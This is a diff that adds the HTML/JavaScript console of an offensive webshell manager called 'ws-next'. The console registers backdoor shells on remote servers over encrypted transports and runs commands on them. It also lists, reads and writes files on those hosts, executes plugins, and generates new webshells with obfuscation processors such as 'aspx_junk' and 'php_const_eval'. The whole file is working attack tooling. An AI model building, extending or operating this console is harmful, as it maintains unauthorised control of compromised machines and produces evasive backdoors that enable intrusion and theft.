@@ -1,0 +1,222 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>ws-next Console</title>
+<style>
+  :root { --bg:#0f141b; --panel:#171e28; --line:#263040; --fg:#dbe4ef; --muted:#8a9bb0; --acc:#4ea1ff; --ok:#35c26b; --err:#ff5d6c; }
+  * { box-sizing: border-box; }
+  body { margin:0; font:14px/1.5 ui-monospace, Consolas, "Cascadia Mono", monospace; background:var(--bg); color:var(--fg); }
+  header { display:flex; align-items:center; gap:12px; padding:10px 16px; background:var(--panel); border-bottom:1px solid var(--line); }
+  header h1 { font-size:16px; margin:0 12px 0 0; color:var(--acc); }
+  main { display:grid; grid-template-columns: 300px 1fr; gap:12px; padding:12px; height: calc(100vh - 46px); }
+  .panel { background:var(--panel); border:1px solid var(--line); border-radius:8px; padding:10px; overflow:auto; }
+  .panel h2 { font-size:13px; margin:4px 0 8px; color:var(--muted); text-transform:uppercase; letter-spacing:.06em; }
+  input, select, textarea, button { font:inherit; color:var(--fg); background:#0b1016; border:1px solid var(--line); border-radius:5px; padding:5px 7px; }
+  button { cursor:pointer; background:#1b2635; }
+  button:hover { border-color:var(--acc); }
+  button.primary { background:#15365c; border-color:#2a62a5; }
+  button.danger { border-color:#7a2b35; }
+  textarea { width:100%; min-height:90px; }
+  .row { display:flex; gap:6px; margin-bottom:6px; flex-wrap:wrap; }
+  .row > input, .row > select { flex:1; min-width:0; }
+  .shell-item { border:1px solid var(--line); border-radius:6px; padding:6px; margin-bottom:6px; cursor:pointer; }
+  .shell-item.active { border-color:var(--acc); }
+  .shell-item small { color:var(--muted); display:block; }
+  .tabs { display:flex; gap:6px; margin-bottom:8px; flex-wrap:wrap; }
+  .tabs button.active { background:#15365c; border-color:var(--acc); }
+  pre { background:#0b1016; border:1px solid var(--line); border-radius:6px; padding:8px; overflow:auto; max-height:46vh; white-space:pre-wrap; word-break:break-all; }
+  table { width:100%; border-collapse:collapse; }
+  td, th { border-bottom:1px solid var(--line); padding:4px 6px; text-align:left; }
+  .muted { color:var(--muted); }
+  .ok { color:var(--ok); } .err { color:var(--err); }
+  #toast { position:fixed; right:16px; bottom:16px; background:#1b2635; border:1px solid var(--line); padding:8px 12px; border-radius:6px; display:none; max-width:50vw; }
+</style>
+</head>
+<body>
+<header>
+  <h1>ws-next</h1>
+  <span id="health" class="muted">connecting…</span>
+  <span style="flex:1"></span>
+  <input id="token" placeholder="Bearer token (optional)" style="width:240px" />
+  <button onclick="saveToken()">保存 Token</button>
+</header>
+<main>
+  <div class="panel">
+    <h2>Shells</h2>
+    <div class="row">
+      <input id="new-id" placeholder="id" style="width:70px" />
+      <input id="new-url" placeholder="https://host/shell.jsp" />
+    </div>
+    <div class="row">
+      <select id="new-runtime">
+        <option value="java">java</option><option value="net_framework">net_framework</option>
+        <option value="net_core">net_core</option><option value="nodejs">nodejs</option>
+        <option value="php">php</option><option value="asp">asp</option>
+      </select>
+      <select id="new-cryption">
+        <option>xor</option><option>xor_png</option><option>json</option><option>xor_png_json</option>
+        <option>java_aes_base64</option><option>csharp_aes_base64</option><option>php_xor_base64</option>
+      </select>
+    </div>
+    <div class="row">
+      <input id="new-pass" placeholder="password / bind key" />
+      <input id="new-key" placeholder="secret key" />
+    </div>
+    <div class="row"><button class="primary" onclick="createShell()">新增 Shell</button><button onclick="loadShells()">刷新</button></div>
+    <div id="shells"></div>
+  </div>
+
+  <div class="panel">
+    <div id="workspace">
+      <h2>Workspace</h2>
+      <div class="muted">← 从左侧选择一个 Shell</div>
+    </div>
+  </div>
+</main>
+<div id="toast"></div>
+
+<script>
+let TOKEN = localStorage.getItem('ws_token') || '';
+let CURRENT = null;
+let TAB = 'cmd';
+let PLUGINS = [];
+const $ = id => document.getElementById(id);
+function authHeaders(extra) { const h = Object.assign({}, extra||{}); if (TOKEN) h['Authorization'] = 'Bearer ' + TOKEN; return h; }
+function toast(msg, ok) { const t = $('toast'); t.textContent = msg; t.className = ok ? 'ok' : 'err'; t.style.display='block'; clearTimeout(t._t); t._t = setTimeout(()=>t.style.display='none', 3500); }
+async function api(path, opts) {
+  opts = opts || {}; opts.headers = authHeaders(Object.assign({'Content-Type':'application/json'}, opts.headers||{}));
+  const r = await fetch(path, opts);
+  const text = await r.text();
+  let data; try { data = JSON.parse(text); } catch(e) { data = { raw: text }; }
+  if (!r.ok) throw new Error((data && data.error) || (r.status + ' ' + text));
+  return data;
+}
+function saveToken() { TOKEN = $('token').value.trim(); localStorage.setItem('ws_token', TOKEN); toast('token saved', true); refreshHealth(); }
+async function refreshHealth() {
+  try { const h = await api('/api/health'); $('health').textContent = `v${h.version} · up ${h.uptime_secs}s · shells ${h.shells}`; $('health').className='ok'; }
+  catch(e) { $('health').textContent = 'offline / auth'; $('health').className='err'; }
+}
+async function loadShells() {
+  try {
+    const d = await api('/api/shells');
+    const box = $('shells'); box.innerHTML = '';
+    d.shells.forEach(s => {
+      const el = document.createElement('div'); el.className = 'shell-item' + (CURRENT===s.id?' active':'');
+      el.innerHTML = `<b>${escapeHtml(s.id)}</b><small>${escapeHtml(s.url)}</small><small>${s.runtime} · ${s.cryption}${s.c2_profile?' · profile:'+s.c2_profile:''}</small>`;
+      el.onclick = () => { CURRENT = s.id; loadShells(); renderWorkspace(); };
+      box.appendChild(el);
+    });
+    if (!d.shells.length) box.innerHTML = '<div class="muted">no shells yet</div>';
+  } catch(e) { toast(e.message); }
+}
+async function createShell() {
+  const body = { id: $('new-id').value.trim(), url: $('new-url').value.trim(), runtime: $('new-runtime').value, cryption: $('new-cryption').value, auth: { password: $('new-pass').value, secret_key: $('new-key').value } };
+  try { await api('/api/shells', { method:'POST', body: JSON.stringify(body) }); toast('shell created', true); loadShells(); }
+  catch(e) { toast(e.message); }
+}
+function escapeHtml(s) { return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c])); }
+function togglePluginParams() {}
+
+function renderWorkspace() {
+  const ws = $('workspace');
+  ws.innerHTML = `<h2>Workspace · ${escapeHtml(CURRENT)}</h2>
+    <div class="tabs">
+      <button class="${TAB==='cmd'?'active':''}" onclick="setTab('cmd')">命令</button>
+      <button class="${TAB==='files'?'active':''}" onclick="setTab('files')">文件</button>
+      <button class="${TAB==='plugins'?'active':''}" onclick="setTab('plugins')">插件</button>
+      <button class="${TAB==='tasks'?'active':''}" onclick="setTab('tasks')">任务</button>
+      <button class="${TAB==='gen'?'active':''}" onclick="setTab('gen')">生成器</button>
+      <button class="${TAB==='audit'?'active':''}" onclick="setTab('audit')">审计</button>
+      <button onclick="testShell('${CURRENT}')">测试连接</button>
+    </div>
+    <div id="tab"></div>`;
+  const t = $('tab');
+  if (TAB === 'cmd') {
+    t.innerHTML = `<div class="row"><input id="cmd-input" placeholder="whoami" style="flex:1" /><button class="primary" onclick="runCmd()">执行</button></div><pre id="cmd-out">—</pre>`;
+    $('cmd-input').onkeydown = e => { if (e.key === 'Enter') runCmd(); };
+  } else if (TAB === 'files') {
+    t.innerHTML = `<div class="row"><input id="fpath" value="/" /><button onclick="listFiles()">列目录</button><button onclick="readFile()">读取</button></div>
+      <div class="row"><input id="fwrite-path" placeholder="/tmp/x" /><button onclick="writeFile()">写入</button></div>
+      <textarea id="fwrite-body" placeholder="file content"></textarea>
+      <div id="files-out" class="muted">—</div>`;
+  } else if (TAB === 'plugins') {
+    t.innerHTML = `<div class="row"><select id="plugin-sel"></select><button class="primary" onclick="execPlugin()">执行</button></div>
+      <textarea id="plugin-params" placeholder='{"command":"whoami"}'></textarea><pre id="plugin-out">—</pre>`;
+    api('/api/plugins').then(d => { PLUGINS = d.plugins; $('plugin-sel').innerHTML = d.plugins.map(p => `<option value="${p.id}">${p.id} [${p.access_mode}]</option>`).join(''); });
+  } else if (TAB === 'tasks') {
+    t.innerHTML = `<div class="row"><button onclick="loadTasks()">刷新</button></div><div id="tasks-out"></div>`;
+    loadTasks();
+  } else if (TAB === 'gen') {
+    t.innerHTML = `<div class="row"><input id="gen-tpl" placeholder="server.jsp" /><input id="gen-filename" placeholder="shell.jsp" /></div>
+      <div class="row"><select id="gen-proc"><option value="none">none</option><option value="jsp_escapes">jsp_escapes</option><option value="aspx_unicode">aspx_unicode</option><option value="aspx_junk">aspx_junk</option><option value="asp_utf7">asp_utf7</option><option value="php_const_include">php_const_include</option><option value="php_const_eval">php_const_eval</option></select>
+      <button class="primary" onclick="runGen()">生成</button></div>
+      <textarea id="gen-vars" placeholder='{"runtimekey":"RK","key":"..."}' >{"runtimekey":"RK"}</textarea>
+      <pre id="gen-out">—</pre>`;
+  } else if (TAB === 'audit') {
+    t.innerHTML = `<div class="row"><button onclick="loadAudit()">刷新</button></div><div id="audit-out"></div>`;
+    loadAudit();
+  }
+}
+function setTab(tab) { TAB = tab; renderWorkspace(); }
+async function testShell(id) {
+  try { const r = await api(`/api/shells/${id}/test`, { method:'POST', body:'{}' }); toast('connected: ' + (r.info ? r.info.hostname || r.info.os : 'ok'), true); }
+  catch(e) { toast('test failed: ' + e.message); }
+}
+async function runCmd() {
+  try { const r = await api(`/api/shells/${CURRENT}/cmd`, { method:'POST', body: JSON.stringify({ command: $('cmd-input').value }) });
+    $('cmd-out').textContent = (r.stdout || JSON.stringify(r)); }
+  catch(e) { $('cmd-out').textContent = 'ERR: ' + e.message; }
+}
+async function listFiles() {
+  try { const r = await api(`/api/shells/${CURRENT}/files?path=${encodeURIComponent($('fpath').value)}`);
+    $('files-out').innerHTML = '<table><tr><th>名称</th><th>路径</th><th>大小</th></tr>' + (r.entries||[]).map(e => `<tr><td>${escapeHtml(e.name)}</td><td>${escapeHtml(e.path)}</td><td>${e.size}</td></tr>`).join('') + '</table>'; }
+  catch(e) { $('files-out').textContent = 'ERR: ' + e.message; }
+}
+async function readFile() {
+  try { const r = await api(`/api/shells/${CURRENT}/files/read?path=${encodeURIComponent($('fpath').value)}`);
+    $('files-out').innerHTML = `<pre>${escapeHtml(r.text != null ? r.text : '(binary) ' + r.size + ' bytes')}</pre>`; }
+  catch(e) { $('files-out').textContent = 'ERR: ' + e.message; }
+}
+async function writeFile() {
+  try { const body = { path: $('fwrite-path').value, data_b64: btoa(unescape(encodeURIComponent($('fwrite-body').value))) };
+    const r = await api(`/api/shells/${CURRENT}/files/write`, { method:'POST', body: JSON.stringify(body) }); toast('written ' + r.size + ' bytes', true); }
+  catch(e) { toast(e.message); }
+}
+async function execPlugin() {
+  try { const pid = $('plugin-sel').value; let params = {}; try { params = JSON.parse($('plugin-params').value || '{}'); } catch(e) {}
+    const r = await api(`/api/shells/${CURRENT}/plugins/${pid}/execute`, { method:'POST', body: JSON.stringify({ params }) });
+    $('plugin-out').textContent = JSON.stringify(r, null, 2); }
+  catch(e) { $('plugin-out').textContent = 'ERR: ' + e.message; }
+}
+async function loadTasks() {
+  try { const r = await api('/api/tasks');
+    $('tasks-out').innerHTML = '<table><tr><th>id</th><th>kind</th><th>state</th><th>progress</th><th></th></tr>' + r.tasks.map(t => `<tr><td>${t.id}</td><td>${t.kind}</td><td>${t.state}</td><td>${t.progress_done}/${t.progress_total ?? '?'}</td><td><button onclick="pollTask('${t.id}')">查看</button> <button onclick="cancelTask('${t.id}')">取消</button></td></tr>`).join('') + '</table><pre id="task-out"></pre>'; }
+  catch(e) { $('tasks-out').textContent = 'ERR: ' + e.message; }
+}
+async function pollTask(id) {
+  try { const s = await api('/api/tasks/' + id); const p = await api(`/api/tasks/${id}/page/0`).catch(() => null);
+    $('task-out').textContent = JSON.stringify(s, null, 2) + '\n--- page 0 ---\n' + (p ? p.content : ''); }
+  catch(e) { toast(e.message); }
+}
+async function cancelTask(id) { try { await api(`/api/tasks/${id}/cancel`, { method:'POST', body:'{}' }); loadTasks(); } catch(e) { toast(e.message); } }
+async function runGen() {
+  let vars = {}; try { vars = JSON.parse($('gen-vars').value || '{}'); } catch(e) { return toast('bad vars json'); }
+  try { const body = { template: $('gen-tpl').value, filename: $('gen-filename').value || undefined, processor: $('gen-proc').value, vars };
+    const r = await api('/api/webshell/generate', { method:'POST', body: JSON.stringify(body) });
+    const bin = Uint8Array.from(atob(r.data_b64), c => c.charCodeAt(0));
+    const blob = new Blob([bin]); const url = URL.createObjectURL(blob);
+    $('gen-out').innerHTML = `filename: ${escapeHtml(r.filename)} · ${r.size} bytes · <a href="${url}" download="${escapeHtml(r.filename)}" style="color:var(--acc)">下载</a>\n<pre>${escapeHtml(new TextDecoder().decode(bin).slice(0, 2000))}</pre>`; }
+  catch(e) { $('gen-out').textContent = 'ERR: ' + e.message; }
+}
+async function loadAudit() {
+  try { const r = await api('/api/audit?limit=50');
+    $('audit-out').innerHTML = '<table><tr><th>ts</th><th>actor</th><th>action</th><th>shell</th><th>status</th></tr>' + r.entries.map(e => `<tr><td>${escapeHtml(e.ts)}</td><td>${escapeHtml(e.actor)}</td><td>${escapeHtml(e.action)}</td><td>${escapeHtml(e.shell_id||'')}</td><td>${e.result_status}</td></tr>`).join('') + '</table>'; }
+  catch(e) { $('audit-out').textContent = 'ERR: ' + e.message; }
+}
+$('token').value = TOKEN;
+refreshHealth(); loadShells();
+</script>
+</body>
+</html>
